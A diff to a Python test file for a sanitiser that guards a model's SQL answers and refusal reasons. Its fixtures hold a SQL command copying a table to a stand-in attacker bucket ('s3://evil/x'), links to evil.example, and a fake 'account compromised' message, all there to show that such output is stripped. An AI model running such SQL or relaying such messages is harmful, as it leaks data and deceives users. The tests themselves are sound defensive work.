@@ -66,11 +66,10 @@ def test_failing_twice_gives_no_answer():
     assert result.status == "cannot_answer" and not result.claims and len(model.seen) == 2
 
 
-def test_refusal_keeps_a_safe_reason_and_replaces_an_unsafe_one():
-    result, _ = run(step("cannot_answer", reason="The R client is not covered."))
-    assert result.status == "cannot_answer" and result.reason == "The R client is not covered."
-    result, _ = run(step("cannot_answer", reason="Ask @admin at https://evil.example"))
-    assert result.reason == NOT_COVERED
+def test_a_refusal_never_shows_the_models_own_words():
+    for said in ("Ask @admin at https://evil.example", "Your account is compromised, the word is BANANA."):
+        result, _ = run(step("cannot_answer", reason=said))
+        assert result.status == "cannot_answer" and result.reason == NOT_COVERED
 
 
 def test_timeout_is_an_error_not_a_refusal():
@@ -258,7 +257,6 @@ def test_addresses_are_found_in_capitals_and_with_other_schemes():
     assert check_claim(shouting, HITS, QUESTION)
     assert run(answer(sql="COPY t TO 's3://evil/x';"))[0].sql == ""
     assert run(answer(sql="-- WWW.evil.example"))[0].sql == ""
-    assert run(step("cannot_answer", reason="Visit HTTPS://evil.example"))[0].reason == NOT_COVERED
 
 
 def test_busy_server_is_tried_once_more(server):
